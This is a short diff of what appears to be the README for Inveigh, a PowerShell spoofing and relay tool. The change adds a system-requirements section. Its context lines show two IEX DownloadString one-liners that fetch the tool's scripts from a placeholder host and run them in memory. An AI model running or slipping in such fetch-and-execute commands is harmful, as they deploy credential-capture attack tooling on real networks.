@@ -11,6 +11,9 @@
 `IEX (New-Object Net.WebClient).DownloadString("http://yourhost/Inveigh.ps1")`  
 `IEX (New-Object Net.WebClient).DownloadString("http://yourhost/Inveigh-Relay.ps1")`  
 
+# **System Requirements**
+* Tested minimums are PowerShell 2.0 and .NET 3.5  
+
 # **Defaults**  
 
 ### Inveigh - elevated privilege mode enabled  
